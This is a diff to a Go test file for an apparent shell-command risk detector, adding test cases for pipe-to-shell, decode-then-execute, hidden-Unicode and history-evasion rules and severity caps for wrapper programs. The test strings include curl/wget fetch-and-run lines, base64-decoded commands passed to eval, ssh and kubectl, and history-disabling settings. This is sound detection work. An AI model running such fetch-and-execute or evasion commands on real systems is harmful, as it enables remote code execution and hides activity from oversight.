@@ -71,6 +71,12 @@ func structuralCases() []structuralCase {
 		"bash < <(curl -s http://example.com/x)",
 		"sh < <(wget -qO- http://example.com/x)",
 		"sudo bash -c 'curl -s http://example.com/x | sh'",
+		"source <(curl -s http://example.com/x)",
+		`source /dev/stdin <<< "$(curl -s http://example.com/x)"`,
+		". /dev/stdin < <(curl -s http://example.com/x)",
+		"wget -qO- http://example.com/x | . /dev/stdin",
+		`ssh host "$(curl -s http://example.com/x)"`,
+		`x=$(curl -s http://example.com/x); source <(echo "$x")`,
 	)...)
 	cs = append(cs, neg(rulePipeToShell,
 		"cat file | grep sh",
@@ -85,9 +91,10 @@ func structuralCases() []structuralCase {
 		"source <(kubectl completion bash)",
 		"source <(grep -v '^#' .env | sed 's/^/export /')",
 		". <(fzf --bash)",
+		"kubectl completion bash | source /dev/stdin",
+		`source /dev/stdin <<< "$(kubectl completion bash)"`,
 		"echo y | bash ./scripts/release.sh -s",
 		"cat /tmp/x | sh ./run.sh -s",
-		"useradd -s /bin/bash -c 'curl -s http://example.com/x | sh' bob",
 		"python3 -c 'x = data | sh'",
 		"python3 <<'EOF'\nx = data | sh\nEOF",
 	)...)
@@ -120,6 +127,16 @@ func structuralCases() []structuralCase {
 		`bash <(echo aWQ= | base64 -d); )`,
 		"echo NFSCA=== | base32 -d | sh",
 		"echo aWQ= | basenc --base64 -d | sh",
+		`x=$(echo aWQgLWE= | base64 -d); eval "$x"; )`,
+		`export x=$(echo aWQ= | base64 -d); $x; )`,
+		`ssh host "$(echo aWQ= | base64 -d)"`,
+		`ssh -p 22 host uptime "$(echo aWQ= | base64 -d)"`,
+		`docker exec -it c "$(echo aWQ= | base64 -d)"`,
+		`kubectl exec pod -c app -- "$(echo aWQ= | base64 -d)"`,
+		`source <(echo aWQ= | base64 -d)`,
+		`chronic sh -c "$(echo aWQ= | base64 -d)"`,
+		`coproc sh -c "$(echo aWQ= | base64 -d)"`,
+		`function f { bash -c "$(echo aWQ= | base64 -d)"; }; f`,
 	)...)
 	cs = append(cs, neg(ruleDecodeThenExecute,
 		"echo aGVsbG8gd29ybGQ= | base64 -d",
@@ -132,12 +149,12 @@ func structuralCases() []structuralCase {
 		`grep -rn perl -e "$(echo Zm9vYmFy | base64 -d)" .`,
 		`X="$(echo aWQ= | base64 -d)"; echo "$X"`,
 		"echo aWQ= | base64 -d | sh script.sh",
-		`useradd -s /bin/bash -c "$(echo aWQ= | base64 -d)" bob`,
-		`useradd -s /bin/bash -c '$(echo aWQ= | base64 -d)' bob`,
 		`x=$(echo aWQ= | base64 -d); x=hi; eval "$x"`,
 		`x=$(echo aWQ= | base64 -d); echo "$x"`,
 		`x=$(echo aWQ= | base64 -d) eval "$x"`,
 		"echo NFSCA=== | base32 | sh",
+		`docker exec c grep "$(echo aWQ= | base64 -d)" f`,
+		`ssh host`,
 	)...)
 	cs = append(cs, pos(ruleEvalVariable,
 		`eval "$cmd"`,
@@ -173,7 +190,6 @@ func structuralCases() []structuralCase {
 		`eval "$(/opt/homebrew/bin/brew shellenv)"`,
 		"eval $(opam env)",
 		`"$(which python3)" -m venv .venv`,
-		"useradd -s /bin/bash -c '$x' bob",
 	)...)
 	cs = append(cs, pos(ruleHighEntropyToken,
 		`curl -H "Authorization: Bearer `+randomBase64(3, 60)+`" https://api.example.com/v1`,
@@ -198,6 +214,8 @@ func structuralCases() []structuralCase {
 		"echo hi > /tmp/\u03bfut.txt",
 		"sudo r\u2060m -rf /tmp/x",
 		"PATH=/tmp/\u200b:$PATH ls",
+		"echo ${U:-/tmp/"+strings.Repeat("a", 130)+"/\u200bx}",
+		"git commit -m 'fix \u202eevil'",
 		"python3 -c 'open(\"/tmp/\u202ex.txt\")'",
 	)...)
 	cs = append(cs, neg(ruleHiddenUnicode,
@@ -223,6 +241,11 @@ func structuralCases() []structuralCase {
 		"HISTSIZE=00",
 		"export HISTFILESIZE=000",
 		"HISTFILE=/dev/null",
+		"HISTSIZE=-0",
+		"HISTSIZE=+0",
+		"HISTSIZE=' 0'",
+		"HISTSIZE='0 '",
+		"export HISTFILESIZE=-00",
 	)...)
 	cs = append(cs, neg(ruleHistoryEvasion,
 		"history | tail",
@@ -232,7 +255,9 @@ func structuralCases() []structuralCase {
 		"export HISTSIZE=10000",
 		"grep HISTFILE ~/.bashrc",
 		"HISTSIZE=100",
-		"useradd -s /bin/bash -c 'unset HISTFILE' bob",
+		"HISTSIZE+=0",
+		"HISTSIZE=0x0",
+		"HISTSIZE=-",
 	)...)
 	cs = append(cs, pos(ruleUnparseable,
 		`echo "unterminated`,
@@ -338,9 +363,82 @@ func TestStructuralSkipsShellRulesOnProgramText(t *testing.T) {
 			t.Fatalf("lang %q: %q, want %q", lang, got, want)
 		}
 	}
-	got := rules(Layer{Depth: 1, Via: ViaShC, Text: text, Lang: LangShell, Weak: true})
-	if want := []string{ruleHiddenUnicode, ruleHighEntropyToken}; !reflect.DeepEqual(got, want) {
+	fs := structural(Layer{Depth: 1, Via: ViaShC, Text: text, Lang: LangShell, Weak: true}, ParseShell(text))
+	var got []string
+	for _, f := range fs {
+		got = append(got, f.Rule+"/"+f.Severity.String())
+		if assertsExecution[f.Rule] != strings.HasSuffix(f.Message, weakSuffix) {
+			t.Fatalf("weak finding %+v", f)
+		}
+	}
+	if want := []string{"pipe-to-shell/medium", "eval-variable/medium", "hidden-unicode/high", "high-entropy-token/low"}; !reflect.DeepEqual(got, want) {
 		t.Fatalf("weak: %q, want %q", got, want)
+	}
+}
+
+// TestWeakRouteFindings: a script found in an argument of a program not
+// known to run it still gets every shell rule, capped at medium; known
+// runners keep full severity. Every weak case here is medium and every
+// strong one above it.
+func TestWeakRouteFindings(t *testing.T) {
+	dec := `"$(echo aWQ= | base64 -d)"`
+	pipe := "'echo aWQ= | base64 -d | sh'"
+	fetch := "'curl -s http://example.com/x | bash'"
+	for _, tc := range []struct {
+		cmd  string
+		rule string
+		sev  Severity
+	}{
+		{"useradd -s /bin/bash -c " + dec + " bob", ruleDecodeThenExecute, Medium},
+		{"useradd -s /bin/bash -c " + fetch + " bob", rulePipeToShell, Medium},
+		{"useradd -s /bin/bash -c '$x' bob", ruleDynamicCommandName, Medium},
+		{"useradd -s /bin/bash -c 'unset HISTFILE' bob", ruleHistoryEvasion, Medium},
+		{"./run sh -c " + pipe, ruleDecodeThenExecute, Medium},
+		{"mywrap bash -c " + fetch, rulePipeToShell, Medium},
+		{"mywrap -x sh -c " + dec, ruleDecodeThenExecute, Medium},
+		{"chronic sh -c " + dec, ruleDecodeThenExecute, Critical},
+		{"torsocks sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"proxychains4 -q bash -c " + fetch, rulePipeToShell, High},
+		{"proxychains bash -c " + fetch, rulePipeToShell, High},
+		{"setpriv --reuid=1000 sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"ip netns exec ns1 sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"cgexec -g cpu:grp sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"gosu app sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"su-exec app sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"sshpass -p pw ssh host sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"faketime '2020-01-01' sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"systemd-inhibit sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"toybox sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"busybox sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"tmux new -d sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"tmux new-session -d -s x bash -c " + fetch, rulePipeToShell, High},
+		{"screen -dm sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"xterm -e sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"coproc sh -c " + pipe, ruleDecodeThenExecute, Critical},
+		{"function f { bash -c " + pipe + "; }; f", ruleDecodeThenExecute, Critical},
+		{"find . -exec sh -c " + dec + ` \;`, ruleDecodeThenExecute, Critical},
+		{"kubectl exec p -- sh -c " + pipe, ruleDecodeThenExecute, Critical},
+	} {
+		var hit *Finding
+		fs := analyse(t, tc.cmd)
+		for i := range fs {
+			if fs[i].Rule == tc.rule && (hit == nil || fs[i].Severity > hit.Severity) {
+				hit = &fs[i]
+			}
+		}
+		switch {
+		case hit == nil:
+			t.Errorf("%s did not fire on %q: %+v", tc.rule, tc.cmd, fs)
+		case hit.Severity != tc.sev:
+			t.Errorf("%s on %q at %v, want %v: %+v", tc.rule, tc.cmd, hit.Severity, tc.sev, *hit)
+		case (tc.sev == Medium) != strings.HasSuffix(hit.Message, weakSuffix):
+			t.Errorf("%s on %q message %q", tc.rule, tc.cmd, hit.Message)
+		}
+	}
+	for _, cmd := range []string{`useradd -s /bin/bash -c "Full Name" bob`, "grep -rn perl -e foo .", "kubectl exec p -- grep -rn perl -e 'system(1)' ."} {
+		if fs := analyse(t, cmd); len(fs) != 0 {
+			t.Errorf("%q: %+v", cmd, fs)
+		}
 	}
 }
 
